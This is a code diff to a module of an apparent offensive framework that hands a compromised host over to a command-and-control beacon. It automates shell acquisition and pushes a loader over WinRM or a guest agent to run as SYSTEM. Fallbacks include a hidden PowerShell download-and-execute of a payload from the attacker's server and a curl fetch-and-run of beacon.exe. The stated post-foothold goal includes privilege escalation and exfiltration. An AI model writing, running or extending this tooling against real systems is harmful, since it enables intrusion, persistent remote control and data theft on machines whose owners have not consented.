@@ -35,6 +35,7 @@ import json
 import logging
 import os
 import pathlib
+import secrets
 import shutil
 import subprocess
 import sys
@@ -47,14 +48,17 @@ from pathlib import Path
 from typing import Any
 
 from core.hardening import sanitize_filename as _sanitize_filename
+from modules.c2_credentials import read_credentials
 from modules.outcome_bus import SESSIONS_DIR
 
 log = logging.getLogger("lazyown.handoff")
 
+AUTO_BEACON_CLIENT_ID: str = "lazyown_auto"
 HANDOFF_FLAG: str = "loop_beacon_handoff"
 HANDOFF_ENV: str = "LAZYOWN_BEACON_HANDOFF"
 POST_FOOTHOLD_GOAL: str = "privilege escalation, situational awareness and exfiltration"
 DEFAULT_DEPLOY_WAIT_S: float = 120.0
+HANDOFF_SHELL_RETRY_S: float = 5.0
 DEFAULT_ROUNDS: int = 8
 HANDOFF_REARM_S: float = 600.0
 HANDOFF_INFLIGHT_S: float = 900.0
@@ -139,16 +143,77 @@ def _resolve_task_id(task_id: str) -> str:
     return str(max(pool, key=_seq).get("task_id", "") or "")
 
 
-def _beacon_is_live(target: str, sessions_dir: Path) -> bool:
-    """Return True when the C2 received a fresh report from the target's beacon.
+def _beacon_checkin(
+    target: str,
+    sessions_dir: Path,
+    payload: dict,
+) -> tuple[str, str]:
+    """Return the C2 client id and last result timestamp for one target.
 
-    Ground truth is the C2's own last-received record (``/api/data`` via
-    :func:`modules.bof_delivery.beacon_last_seen`), never the disk
-    history: a destroyed lab container leaves fresh-looking files
-    behind while its implant is long gone. When the C2 is unreachable
-    the beacon counts as dead — a handoff cannot deploy without the C2
-    anyway, so failing closed re-arms a deploy attempt instead of
-    sleeping on a stale marker.
+    The canonical source is the C2 result history written by
+    :mod:`lazyc2.beacons.service` (``read_records``). The live
+    ``/api/data`` result map is only a fallback because it is rebuilt when
+    the C2 restarts and can briefly lag the JSONL history.
+
+    Args:
+        target: Host address reported in the beacon record ``ips``.
+        sessions_dir: Sessions directory holding the history files.
+        payload: Live payload mapping for the authenticated C2 query.
+
+    Returns:
+        ``(client_id, timestamp)``; both empty when no beacon reports for
+        the target.
+    """
+    try:
+        from modules.beacon_history import BeaconHistoryConfig, read_records
+        from modules.bof_delivery import (
+            BofDeliveryConfig,
+            beacon_for_target,
+            beacon_last_seen,
+            connected_clients,
+        )
+    except Exception:
+        return "", ""
+    cfg = BofDeliveryConfig(sessions_dir=sessions_dir)
+    expected = str(payload.get("beacon_client_id", "") or AUTO_BEACON_CLIENT_ID).strip()
+    history_cfg = BeaconHistoryConfig(base_dir=Path(sessions_dir).parent)
+    try:
+        history = read_records(expected, config=history_cfg)
+    except Exception:
+        history = []
+    for row in reversed(history):
+        ips = {ip.strip() for ip in str(row.get("ips", "") or "").split(",")}
+        if target in ips:
+            return expected, str(row.get("timestamp", "") or "")
+    try:
+        if expected in connected_clients(cfg, payload):
+            stamp = str(history[-1].get("timestamp", "") or "") if history else datetime.now(UTC).isoformat()
+            return expected, stamp
+    except Exception:
+        pass
+    try:
+        client_id = beacon_for_target(target, config=cfg, payload=payload)
+    except Exception:
+        return "", ""
+    if not client_id or client_id != expected:
+        return "", ""
+    stamp = ""
+    try:
+        history = read_records(client_id, config=history_cfg)
+        if history:
+            stamp = str(history[-1].get("timestamp", "") or "")
+    except Exception:
+        stamp = ""
+    if not stamp:
+        try:
+            stamp = str(beacon_last_seen(client_id, config=cfg, payload=payload) or "")
+        except Exception:
+            stamp = ""
+    return client_id, stamp
+
+
+def _beacon_is_live(target: str, sessions_dir: Path) -> bool:
+    """Return True when a C2 check-in record for ``target`` is fresh.
 
     Args:
         target: Host to check.
@@ -161,21 +226,72 @@ def _beacon_is_live(target: str, sessions_dir: Path) -> bool:
         implant is gone or unreachable and a fresh deploy is correct.
     """
     try:
-        from modules.bof_delivery import BofDeliveryConfig, beacon_for_target, beacon_last_seen
+        from core.config import load_payload
 
-        cfg = BofDeliveryConfig(sessions_dir=sessions_dir)
-        client_id = beacon_for_target(target, config=cfg)
-        if not client_id:
-            return False
-        stamp = str(beacon_last_seen(client_id, config=cfg) or "").strip()
-        if not stamp:
-            return False
+        payload = load_payload() or {}
+    except Exception:
+        payload = {}
+    client_id, stamp = _beacon_checkin(target, sessions_dir, payload)
+    if not client_id or not stamp:
+        return False
+    try:
         moment = datetime.fromisoformat(stamp.replace("Z", "+00:00"))
         if moment.tzinfo is None:
             moment = moment.replace(tzinfo=UTC)
         return (datetime.now(UTC) - moment).total_seconds() <= BEACON_LIVENESS_S
     except Exception:
         return False
+
+
+def _wait_for_beacon_client(
+    target: str,
+    sessions_dir: Path,
+    payload: dict,
+    timeout_s: float,
+    tlog: Callable[[str], None],
+) -> str:
+    """Wait until the C2 records a fresh beacon from ``target``.
+
+    Args:
+        target: Host the loader was launched on.
+        sessions_dir: Sessions directory holding beacon history.
+        payload: Live payload mapping.
+        timeout_s: Wall-clock budget for the first check-in.
+        tlog: Log callback for the waiting line.
+
+    Returns:
+        The client id that reported, or an empty string on timeout.
+    """
+    deadline = time.monotonic() + max(0.0, timeout_s)
+    started_at = datetime.now(UTC).timestamp()
+    expected = str(payload.get("beacon_client_id", "") or AUTO_BEACON_CLIENT_ID).strip()
+    probe = f"echo LZ_CHECKIN_{secrets.token_hex(4)}"
+    try:
+        from modules.bof_delivery import BofDeliveryConfig, queue_to_beacon
+
+        if queue_to_beacon(expected, probe, BofDeliveryConfig(sessions_dir=sessions_dir), payload):
+            tlog(f"[handoff] queued active check-in probe '{probe}' for {expected}")
+        else:
+            tlog("[handoff] active check-in probe could not be queued; waiting passively")
+    except Exception as exc:
+        tlog(f"[handoff] active check-in probe skipped: {exc}")
+    tlog(f"[handoff] waiting up to {timeout_s:.0f}s for beacon check-in from {target}")
+    while True:
+        client_id, stamp = _beacon_checkin(target, sessions_dir, payload)
+        if client_id and stamp:
+            try:
+                moment = datetime.fromisoformat(stamp.replace("Z", "+00:00"))
+                if moment.tzinfo is None:
+                    moment = moment.replace(tzinfo=UTC)
+                if moment.timestamp() >= started_at - 5:
+                    tlog(f"[handoff] C2 check-in confirmed: client={client_id} last_seen={stamp}")
+                    return client_id
+            except ValueError:
+                log.debug("beacon check-in timestamp invalid for %s: %s", client_id, stamp)
+        remaining = deadline - time.monotonic()
+        if remaining <= 0:
+            return ""
+        time.sleep(min(HANDOFF_SHELL_RETRY_S, remaining))
 
 
 def _marker_age_seconds(marker: Path, state: dict[str, Any]) -> float | None:
@@ -379,6 +495,7 @@ def maybe_beacon_handoff(
         env = {key: value for key, value in os.environ.items() if not key.lower().endswith("_proxy")}
         env["NO_PROXY"] = "*"
         env["no_proxy"] = "*"
+        env["LAZYOWN_AUTO_CRYPTO"] = "0"
         with open(log_path, "ab", buffering=0) as log_file:
             subprocess.Popen(
                 worker_args,
@@ -392,8 +509,8 @@ def maybe_beacon_handoff(
         _mark_status(host, sessions_dir, "failed")
         return False
     log(
-        f"[handoff] foothold on {host}: handoff worker started; "
-        f"beacon deploy result in sessions/{_MARKER_PREFIX}{_sanitize_filename(host)}.log"
+        f"[handoff] foothold on {host}: shell-to-beacon handoff worker started; "
+        f"deployment result in sessions/{_MARKER_PREFIX}{_sanitize_filename(host)}.log"
     )
     return True
 
@@ -485,6 +602,10 @@ def _handoff_worker(
             sys.stdout.flush()
         except Exception:
             pass
+        try:
+            activity("status", line)
+        except NameError:
+            pass
 
     def activity(kind: str, text: str) -> None:
         if not task_id:
@@ -496,78 +617,118 @@ def _handoff_worker(
         except Exception:
             pass
 
+    worker_log = sessions_dir / f"{_MARKER_PREFIX}{_sanitize_filename(target)}.log"
+
+    def fail(reason: str) -> None:
+        """Record a loud, truthful handoff failure in log and activity board."""
+        tlog(f"[handoff] FAILED: {reason}")
+        activity("failed", f"handoff FAILED for {target}: {reason}; log=sessions/{worker_log.name}")
+        _mark_status(target, sessions_dir, "failed")
+
     try:
-        activity("start", f"handoff worker started for {target} (source={source})")
+        activity("start", f"handoff worker started for {target} (source={source}); log=sessions/{worker_log.name}")
         from modules.beacon_loop import BeaconLoopConfig, run_beacon_loop, write_report
         from modules.bof_delivery import deploy_client
+
+        def finish_beacon(client_id: str) -> None:
+            """Drive the post-check-in playbook for one live beacon."""
+            if not client_id:
+                fail("beacon delivery finished but no client id/check-in arrived; beacon_loop NOT started")
+                return
+            if not _beacon_is_live(target, sessions_dir):
+                fail(f"beacon {client_id} is not live in the C2; beacon_loop NOT started")
+                return
+            _mark_status(target, sessions_dir, "deployed", client_id=client_id)
+            activity("deployed", f"beacon {client_id} checked in on {target}; starting beacon_loop")
+            tlog(f"[handoff] beacon {client_id} checked in on {target}; starting beacon_loop")
+            config = BeaconLoopConfig(client_id=client_id, goal=POST_FOOTHOLD_GOAL, rounds=rounds)
+            report = run_beacon_loop(config, log=tlog, sessions_dir=sessions_dir)
+            write_report(report, sessions_dir=sessions_dir)
+            tlog(f"[handoff] beacon_loop finished for {client_id} verdict={report.verdict}")
+            activity(
+                "complete",
+                f"beacon_loop {client_id} verdict={report.verdict} queued={len(report.commands_queued)}",
+            )
 
         try:
             from core.config import load_payload as _load_payload
             from modules.atomic_exploit_bridge import open_shell
 
             payload = _load_payload() or {}
-            if not _ensure_c2_for_handoff(payload, tlog):
-                _mark_status(target, sessions_dir, "failed")
+            if _target_os_is_windows(target, sessions_dir) and all(_handoff_credentials(payload)):
+                if not _ensure_c2_for_handoff(payload, tlog):
+                    fail("C2 is not reachable; cannot deploy a beacon")
+                    return
+                client_id = _deliver_windows_beacon(payload, tlog, sessions_dir, target, wait_s)
+                if client_id:
+                    finish_beacon(client_id)
+                else:
+                    fail(
+                        "compressloader, CVE-2022-22077 and beacon.exe all failed to "
+                        "produce a beacon check-in; beacon_loop NOT started"
+                    )
                 return
-            rce_session = None
             shell_spec = open_shell(target, lhost=str(payload.get("lhost", "127.0.0.1") or "127.0.0.1"))
-            if shell_spec is None:
+            rce_session = None
+            deadline = time.monotonic() + max(0.0, wait_s)
+            while shell_spec is None and rce_session is None:
+                session_kind = ""
                 rce_session = _php2shell_session_for(target, payload=payload)
                 if rce_session is not None:
-                    tlog(f"[handoff] php2shell HTTP RCE session confirmed on {target}")
+                    session_kind = "php2shell HTTP RCE"
                 else:
                     rce_session = _webshell_session_for(target, payload=payload)
-                    if rce_session is None:
+                    if rce_session is not None:
+                        session_kind = "command webshell"
+                if rce_session is not None:
+                    tlog(f"[handoff] {session_kind} session confirmed on {target}")
+                    break
+                if time.monotonic() >= deadline:
+                    fail(
+                        f"no exec-capable shell, php2shell RCE or command webshell on {target} "
+                        f"within {wait_s:.0f}s; cannot deliver beacon"
+                    )
+                    return
+                tlog(f"[handoff] no exec-capable shell yet on {target}; retrying beacon delivery")
+                time.sleep(min(HANDOFF_SHELL_RETRY_S, max(0.0, deadline - time.monotonic())))
+            if not _ensure_c2_for_handoff(payload, tlog):
+                fail("C2 is not reachable; cannot deploy a beacon")
+                return
+            if shell_spec is not None:
+                windows_platform = "windows" in [str(p).lower() for p in (shell_spec.platforms or [])]
+                if windows_platform or _target_os_is_windows(target, sessions_dir):
+                    if not windows_platform:
                         tlog(
-                            f"[handoff] no exec-capable shell, php2shell RCE or command webshell "
-                            f"for {target}; cannot deliver beacon"
+                            f"[handoff] shell spec {getattr(shell_spec, 'id', '?')} carries no windows "
+                            "platform tag, but the target OS evidence says windows — Windows delivery path"
                         )
-                        _mark_status(target, sessions_dir, "failed")
-                        return
-                    tlog(f"[handoff] command webshell session confirmed on {target}")
-            elif "windows" in [str(platform).lower() for platform in (shell_spec.platforms or [])]:
-                _deploy_windows_beacon_winbox(payload, tlog, sessions_dir, target)
-                return
-            elif _target_os_is_windows(target, sessions_dir):
-                tlog(
-                    f"[handoff] shell spec {getattr(shell_spec, 'id', '?')} carries no windows "
-                    "platform tag, but the target OS evidence says windows — Windows delivery path"
-                )
-                _deploy_windows_beacon_winbox(payload, tlog, sessions_dir, target)
-                return
+                    client_id = _deliver_windows_beacon(
+                        payload, tlog, sessions_dir, target, wait_s
+                    )
+                    if client_id:
+                        finish_beacon(client_id)
+                    else:
+                        fail(
+                            "compressloader, CVE-2022-22077 and beacon.exe all failed to "
+                            "produce a beacon check-in; beacon_loop NOT started"
+                        )
+                    return
         except Exception as exc:
-            tlog(f"[handoff] shell open for {target} failed: {exc}")
-            _mark_status(target, sessions_dir, "failed")
+            fail(f"shell open for {target} failed: {exc}")
             return
         result = deploy_client("blacksandbeacon", target, wait=wait_s, session=rce_session)
         if not result.get("success"):
-            tlog(f"[handoff] beacon deploy failed for {target}: {result.get('reason', 'unknown')}")
-            _mark_status(target, sessions_dir, "failed")
+            fail(f"beacon deploy failed for {target}: {result.get('reason', 'unknown')}")
             return
-        client_id = str(result.get("client_id", "") or "").strip()
-        if not client_id:
-            tlog(f"[handoff] beacon deployed on {target} without a client id")
-            _mark_status(target, sessions_dir, "failed")
-            return
-        _mark_status(target, sessions_dir, "deployed", client_id=client_id)
-        activity("deployed", f"beacon {client_id} checked in on {target}; starting beacon_loop")
-        tlog(f"[handoff] beacon {client_id} checked in on {target}; starting beacon_loop")
-        config = BeaconLoopConfig(client_id=client_id, goal=POST_FOOTHOLD_GOAL, rounds=rounds)
-        report = run_beacon_loop(config, log=tlog, sessions_dir=sessions_dir)
-        write_report(report, sessions_dir=sessions_dir)
-        tlog(f"[handoff] beacon_loop finished for {client_id} verdict={report.verdict}")
-        activity(
-            "complete",
-            f"beacon_loop {client_id} verdict={report.verdict} queued={len(report.commands_queued)}",
-        )
+        finish_beacon(str(result.get("client_id", "") or "").strip())
     except Exception as exc:
-        tlog(f"[handoff] beacon handoff for {target} failed: {exc}")
-        _mark_status(target, sessions_dir, "failed")
+        fail(f"beacon handoff for {target} raised: {exc}")
 
 
 WINDOWS_LOADER_KNOB: str = "loop_windows_hyperloader"
 _WINRM_EXEC_TIMEOUT_S: int = 240
 _WINRM_VERIFY_TIMEOUT_S: int = 90
+_WINRM_FIRE_TIMEOUT_S: int = 5
 _WINRM_TOOLS: tuple[str, ...] = ("nxc", "netexec")
 
 
@@ -747,7 +908,7 @@ def _winrm_exec(target: str, user: str, password: str, command: str, timeout: in
     return completed.returncode == 0 and "Executed command" in output, output
 
 
-def _deploy_windows_beacon_winrm(
+def _deploy_windows_loader_winrm(
     payload: dict,
     tlog: Callable[[str], None],
     sessions_dir: Path,
@@ -806,7 +967,20 @@ def _deploy_windows_beacon_winrm(
         "(Resolve-Path .\\loader4.exe).Path "
         f"-ArgumentList '{lhost}','{http_port}','/s/payload.bin','2' -WindowStyle Hidden\""
     )
-    tlog(f"[handoff] winrm delivery to {target} (user={user}, stage={lhost}:{http_port})")
+    staged_loader = sessions_dir / _LOADER_NAME
+    staged_payload = sessions_dir / _STAGE_NAME
+    force_build = _automated_beacon_needs_build(sessions_dir, payload)
+    if force_build or not staged_loader.is_file() or not staged_payload.is_file():
+        if force_build:
+            tlog("[handoff] staged config is not the automated client id; rebuilding beacon")
+        if not _run_chain_prep(target, sessions_dir, tlog, force=force_build):
+            tlog("[handoff] loader artefacts are still missing; refusing WinRM delivery")
+            return False
+    expected_size = staged_loader.stat().st_size if staged_loader.is_file() else 0
+    if expected_size <= 0:
+        tlog("[handoff] staged loader4.exe is missing; refusing WinRM delivery")
+        return False
+    tlog(f"[handoff] winrm delivery to {target} (user={user}, stage={lhost}:{http_port}, loader={expected_size}B)")
     ok, output = _winrm_exec(target, user, password, fetch, _WINRM_EXEC_TIMEOUT_S)
     size = 0
     for line in (output or "").splitlines():
@@ -819,6 +993,12 @@ def _deploy_windows_beacon_winrm(
         tail = (output or "").strip()[-300:].replace("\n", " | ")
         tlog(f"[handoff] winrm fetch failed (size={size}): {tail or 'no output'}")
         return False
+    if size != expected_size:
+        tlog(
+            f"[handoff] winrm fetch size mismatch: target={size}B staged={expected_size}B; "
+            "the target fetched a 404/error page, not the loader"
+        )
+        return False
     ok, output = _winrm_exec(target, user, password, fire, _WINRM_EXEC_TIMEOUT_S)
     if not ok:
         tail = (output or "").strip()[-300:].replace("\n", " | ")
@@ -828,11 +1008,9 @@ def _deploy_windows_beacon_winrm(
     ok, output = _winrm_exec(target, user, password, "tasklist", _WINRM_VERIFY_TIMEOUT_S)
     running = "loader4.exe" in (output or "").lower()
     if running:
-        tlog("[handoff] loader4.exe confirmed running on the target")
-        _mark_status(target, sessions_dir, "deployed")
+        tlog("[handoff] loader4.exe confirmed running on the target; awaiting beacon check-in")
     else:
         tlog("[handoff] loader not visible yet — check-in may still land (stage wrap + fetch take a moment)")
-        _mark_status(target, sessions_dir, "pending")
     return True
 """Payload flag that probes the WHvP isolated execution environment after
 the Windows beacon deploys (auto_pwn -> HyperLoader integration)."""
@@ -862,7 +1040,37 @@ def _flag(payload: dict, key: str) -> bool:
     return str(value or "").strip().lower() in ("true", "yes", "on", "1")
 
 
-def _run_chain_prep(host: str, sessions_dir: Path, tlog: Callable[[str], None]) -> bool:
+def _automated_beacon_needs_build(sessions_dir: Path, payload: dict) -> bool:
+    """Return True when the staged beacon config is stale.
+
+    Args:
+        sessions_dir: Sessions directory holding the staged config.
+        payload: Live payload mapping (optional ``beacon_client_id``).
+
+    Returns:
+        True when the config is missing, names another client, or embeds
+        credentials that no longer match the live ``.c2_credentials.txt``.
+    """
+    expected = str(payload.get("beacon_client_id", "") or AUTO_BEACON_CLIENT_ID).strip()
+    config = sessions_dir / "implant_config_windows.json"
+    try:
+        data = json.loads(config.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return True
+    if str(data.get("name", "") or "").strip() != expected:
+        return True
+    user, password = read_credentials(sessions_dir.parent / ".c2_credentials.txt")
+    if not user or not password:
+        return False
+    return str(data.get("username", "") or "").strip() != user or str(data.get("password", "") or "") != password
+
+
+def _run_chain_prep(
+    host: str,
+    sessions_dir: Path,
+    tlog: Callable[[str], None],
+    force: bool = False,
+) -> bool:
     """Run the delivery-prep steps of the compressloader chain, detached.
 
     Spawns ``lazyown.py --headless --run-chain`` with a ``--step`` filter so
@@ -880,7 +1088,7 @@ def _run_chain_prep(host: str, sessions_dir: Path, tlog: Callable[[str], None]) 
     """
     loader = Path("sessions") / _LOADER_NAME
     stage = Path("sessions") / _STAGE_NAME
-    if loader.exists() and stage.exists():
+    if not force and loader.exists() and stage.exists():
         return True
     command = f"apt_chain apt_compressloader_beacon --target {host} --step {_CHAIN_PREP_STEPS} --no-checkpoint"
     log_path = sessions_dir / f"chain_prep_{_sanitize_filename(host)}.log"
@@ -895,10 +1103,11 @@ def _run_chain_prep(host: str, sessions_dir: Path, tlog: Callable[[str], None]) 
     ]
     try:
         sessions_dir.mkdir(parents=True, exist_ok=True)
-        tlog(f"[handoff] loader artefacts missing; running chain prep: {command}")
+        tlog(f"[handoff] loader artefacts missing; running chain prep (may take minutes): {command}")
         env = {key: value for key, value in os.environ.items() if not key.lower().endswith("_proxy")}
         env["NO_PROXY"] = "*"
         env["no_proxy"] = "*"
+        env["LAZYOWN_AUTO_CRYPTO"] = "0"
         with open(log_path, "ab", buffering=0) as log_file:
             subprocess.Popen(
                 worker_args,
@@ -959,39 +1168,35 @@ def _run_hyperloader_probe(target: str, tlog: Callable[[str], None]) -> None:
         tlog(f"[handoff] hyperloader probe failed: {exc}")
 
 
-def _deploy_windows_beacon_winbox(
+def _deploy_windows_loader(
     payload: dict,
     tlog: Callable[[str], None],
     sessions_dir: Path,
     target: str,
-) -> None:
-    """Deploy the stage-1/2 Windows beacon over the WinBox guest agent.
+) -> bool:
+    """Launch the Windows loader through WinRM or the WinBox guest agent.
 
     The guest agent runs as SYSTEM, so the detached loader (and the
-    beacon it reflects in memory) inherits SYSTEM — the identity
-    evidence the gym challenges ask for. When the staged artefacts are
-    missing, the delivery-prep steps of
-    ``apt_chain apt_compressloader_beacon`` run first (chain prep, see
-    :func:`_run_chain_prep`), so a Windows shell from auto_pwn ends in a
-    deployed beacon without operator intervention. Non-lab Windows
-    targets are never touched: the chain's ``deliver=winrm`` path prints
-    the stage-1 one-liner for the operator's WinRM shell instead.
+    beacon it reflects in memory) inherits SYSTEM. The caller is
+    responsible for waiting for a real C2 check-in and only then marking
+    the handoff deployed.
 
     Args:
         payload: Live payload.json mapping (lhost, http_port).
         tlog: Log callback.
         sessions_dir: Sessions directory (status markers).
         target: Target address.
-    """
-    from pathlib import Path as _Path
 
+    Returns:
+        True when a delivery channel accepted the launch, False otherwise.
+    """
     from modules import winbox_gym
 
     status = winbox_gym.vm_status() or {}
     vm_ip = str(status.get("ip", "") or "")
     if vm_ip != target:
-        if _deploy_windows_beacon_winrm(payload, tlog, sessions_dir, target):
-            return
+        if _deploy_windows_loader_winrm(payload, tlog, sessions_dir, target):
+            return True
         tlog(
             f"[handoff] {target} is not the WinBox lab VM (agent IP {vm_ip or 'unknown'}) and "
             "the WinRM channel is unavailable — stage the delivery with "
@@ -1004,24 +1209,23 @@ def _deploy_windows_beacon_winbox(
             "lineage: hijack a connected session with tscon /dest, or ride the "
             "TSVCPIPE virtual channel) once an interactive RDP foothold exists"
         )
-        _mark_status(target, sessions_dir, "manual")
-        return
+        return False
     lhost = str(payload.get("lhost", "") or "")
     http_port = str(payload.get("http_port", 8080) or 8080)
     if not lhost:
         tlog("[handoff] payload lhost empty; cannot stage beacon delivery")
-        _mark_status(target, sessions_dir, "failed")
-        return
-    if not _run_chain_prep(target, sessions_dir, tlog):
-        _mark_status(target, sessions_dir, "manual")
-        return
-    loader = _Path("sessions") / _LOADER_NAME
+        return False
+    force_build = _automated_beacon_needs_build(sessions_dir, payload)
+    if force_build:
+        tlog("[handoff] staged config is not the automated client id; rebuilding beacon")
+    if not _run_chain_prep(target, sessions_dir, tlog, force=force_build):
+        return False
+    loader = sessions_dir / _LOADER_NAME
     tlog("[handoff] uploading loader over VirtIO-FS (guest agent runs as SYSTEM)")
     upload = winbox_gym.run_cli(["upload", str(loader)], timeout=180)
     if not upload.get("ok"):
         tlog(f"[handoff] loader upload failed: {str(upload.get('output'))[-200:]}")
-        _mark_status(target, sessions_dir, "failed")
-        return
+        return False
     launch = winbox_gym.run_cli(
         [
             "exec",
@@ -1040,20 +1244,216 @@ def _deploy_windows_beacon_winbox(
     )
     if not launch.get("ok"):
         tlog(f"[handoff] loader launch failed: {str(launch.get('output'))[-200:]}")
-        _mark_status(target, sessions_dir, "failed")
-        return
+        return False
     tlog(f"[handoff] loader detached as SYSTEM; beacon pulls /s/payload.bin from {lhost}:{http_port}")
     verify = winbox_gym.run_cli(["exec", "--timeout", "60", "tasklist"], timeout=120)
     running = _LOADER_NAME in str(verify.get("output") or "").lower()
     if running:
-        tlog("[handoff] loader4.exe confirmed running on the guest (SYSTEM)")
-        _mark_status(target, sessions_dir, "deployed")
+        tlog("[handoff] loader4.exe confirmed running on the guest (SYSTEM); awaiting beacon check-in")
     else:
         tlog("[handoff] loader not visible yet — check-in may still land (stage wrap + fetch take a moment)")
-        _mark_status(target, sessions_dir, "pending")
     if _flag(payload, WINDOWS_LOADER_KNOB):
         tlog("[handoff] probing the WHvP isolated execution environment (loop_windows_hyperloader)")
         _run_hyperloader_probe(target, tlog)
+    return True
+
+
+_WINDOWS_CVE_FALLBACK: str = "CVE-2022-22077"
+_WINDOWS_FALLBACK_TIMEOUT_S: int = 900
+
+
+def _run_headless_fallback(command: str, timeout_s: int, tlog: Callable[[str], None]) -> bool:
+    """Run one LazyOwn headless command for a Windows delivery fallback.
+
+    Args:
+        command: Shell command line to execute (no shell interpolation here).
+        timeout_s: Wall-clock budget.
+        tlog: Log callback.
+
+    Returns:
+        True when the headless command exited zero.
+    """
+    from core.safe_exec import safe_run_argv
+
+    argv = [sys.executable, "-u", "lazyown.py", "--headless", "--json-output", "--command", command]
+    tlog(f"[handoff] fallback: {command}")
+    try:
+        completed = safe_run_argv(
+            argv,
+            timeout=float(timeout_s),
+            extra_env={"NO_PROXY": "*", "no_proxy": "*", "LAZYOWN_AUTO_CRYPTO": "0"},
+        )
+    except Exception as exc:
+        tlog(f"[handoff] fallback command failed: {exc}")
+        return False
+    output = ((completed.stdout or "") + (completed.stderr or "")).strip()
+    if output:
+        tlog(f"[handoff] fallback output: {output[-300:]}")
+    return completed.returncode == 0
+
+
+def _fallback_stage_endpoint(payload: dict, target: str) -> tuple[str, str]:
+    """Return ``(host, http_port)`` for fallback stage URLs."""
+    host = str(payload.get("c2_bind_address", "") or "").strip()
+    if host in ("", "0.0.0.0", "::", "*"):
+        host = _reachable_source_ip(target)
+    return host, str(payload.get("http_port", 8080) or 8080)
+
+
+def _deploy_windows_cve22077(
+    payload: dict,
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+) -> bool:
+    """Deliver the CVE-2022-22077 PowerShell fallback over WinRM."""
+    user, password = _handoff_credentials(payload)
+    if not user or not password:
+        return False
+    if not _run_headless_fallback(f"lazy_addon run {_WINDOWS_CVE_FALLBACK}", _WINDOWS_FALLBACK_TIMEOUT_S, tlog):
+        return False
+    ps1 = sessions_dir / "payload.ps1"
+    if not ps1.is_file() or ps1.stat().st_size <= 0:
+        tlog("[handoff] CVE-2022-22077 fallback produced no sessions/payload.ps1")
+        return False
+    host, port = _fallback_stage_endpoint(payload, target)
+    if not host:
+        return False
+    url = f"http://{host}:{port}/s/payload.ps1"
+    command = f'cmd /c start "" /b powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString(\'{url}\')"'
+    tlog(f"[handoff] CVE-2022-22077 fallback: downloading {url} over WinRM")
+    ok, output = _winrm_exec(target, user, password, command, _WINRM_EXEC_TIMEOUT_S)
+    if not ok:
+        tlog(f"[handoff] CVE-2022-22077 fallback failed: {(output or '')[-300:]}")
+        return False
+    tlog("[handoff] CVE-2022-22077 payload fired over WinRM; awaiting beacon check-in")
+    return True
+
+
+def _deploy_windows_beacon_only(
+    payload: dict,
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+) -> bool:
+    """Deliver ``beacon.exe`` alone ("beacon only") over WinRM.
+
+    The stub only fetches the stage-2 ciphertext; it does not perform the
+    reflective injection by itself on this lab, so the direct fallback
+    prefers the full ``beacon.exe`` that the operator verified manually.
+    If it is absent, fall back to ``stub.exe`` for compatibility.
+
+    Args:
+        payload: Live payload mapping.
+        tlog: Log callback.
+        sessions_dir: Sessions directory (staged artefacts).
+        target: Victim address.
+
+    Returns:
+        True when the binary was fetched and launched over WinRM.
+    """
+    user, password = _handoff_credentials(payload)
+    if not user or not password:
+        return False
+    host, _http_port = _fallback_stage_endpoint(payload, target)
+    if not host:
+        return False
+    beacon = sessions_dir / "beacon.exe"
+    if not beacon.is_file():
+        source = Path(__file__).resolve().parent.parent / "external/.exploit/beacon/beacon.exe"
+        try:
+            if source.is_file():
+                sessions_dir.mkdir(parents=True, exist_ok=True)
+                shutil.copy2(source, beacon)
+                tlog(f"[handoff] staged beacon.exe from {source}")
+        except OSError as exc:
+            tlog(f"[handoff] could not stage beacon.exe: {exc}")
+    if not beacon.is_file() or beacon.stat().st_size <= 0:
+        tlog("[handoff] beacon-only fallback has no sessions/beacon.exe")
+        return False
+    if _automated_beacon_needs_build(sessions_dir, payload):
+        tlog("[handoff] staged beacon credentials/key are stale; rebuilding before delivery")
+        if not _run_chain_prep(target, sessions_dir, tlog, force=True):
+            tlog("[handoff] beacon rebuild failed; refusing stale direct fallback")
+            return False
+    _winrm_exec(
+        target,
+        user,
+        password,
+        'powershell -nop -c "Get-Process -Name beacon* -ErrorAction SilentlyContinue | Stop-Process -Force"',
+        _WINRM_VERIFY_TIMEOUT_S,
+    )
+    from core.c2_keyring import forget_client_key
+
+    client_id = str(payload.get("beacon_client_id", "") or AUTO_BEACON_CLIENT_ID).strip()
+    forget_client_key(client_id, sessions_dir)
+    c2_port = str(payload.get("c2_port", 4444) or 4444)
+    expected = beacon.stat().st_size
+    url = f"https://{host}:{c2_port}/s/beacon.exe"
+    remote = rf"%USERPROFILE%\Documents\beacon_{secrets.token_hex(4)}.exe"
+    fetch = (
+        f'cmd /c curl.exe -s -k --max-time 20 -o "{remote}" {url}'
+        f' & for %F in ("{remote}") do @echo BEACON:%~zF'
+    )
+    tlog(f"[handoff] beacon-only fallback: fetching {url} over WinRM")
+    ok, output = _winrm_exec(target, user, password, fetch, _WINRM_EXEC_TIMEOUT_S)
+    size = 0
+    for line in (output or "").splitlines():
+        if "BEACON:" in line:
+            try:
+                size = int(line.rsplit("BEACON:", 1)[1].strip())
+            except ValueError:
+                size = 0
+    if not ok or size != expected:
+        tlog(f"[handoff] beacon-only fetch failed (target={size}B staged={expected}B)")
+        return False
+    fire = f'cmd /c "{remote}"'
+    _fire_ok, fire_output = _winrm_exec(target, user, password, fire, _WINRM_FIRE_TIMEOUT_S)
+    tail = (fire_output or "").strip()[-300:].replace("\n", " | ")
+    tlog(f"[handoff] beacon.exe fired over WinRM; launcher={tail or 'no output'}")
+    return True
+
+
+def _deliver_windows_beacon(
+    payload: dict,
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+    wait_s: float,
+) -> str:
+    """Try Windows delivery stages and require a real C2 check-in after each.
+
+    Args:
+        payload: Live payload mapping.
+        tlog: Log callback.
+        sessions_dir: Sessions directory (status markers).
+        target: Victim address.
+        wait_s: Check-in budget per delivery stage.
+
+    Returns:
+        The live client id, or an empty string when every stage failed.
+    """
+    stages: tuple[tuple[str, Callable[..., bool]], ...] = (
+        ("compressloader", _deploy_windows_loader),
+        ("CVE-2022-22077", _deploy_windows_cve22077),
+        ("beacon.exe", _deploy_windows_beacon_only),
+    )
+    for index, (name, deploy) in enumerate(stages):
+        if index:
+            tlog(f"[handoff] no beacon after previous stage; trying {name} fallback")
+        try:
+            launched = bool(deploy(payload, tlog, sessions_dir, target))
+        except Exception as exc:
+            tlog(f"[handoff] {name} delivery raised: {exc}")
+            launched = False
+        if not launched:
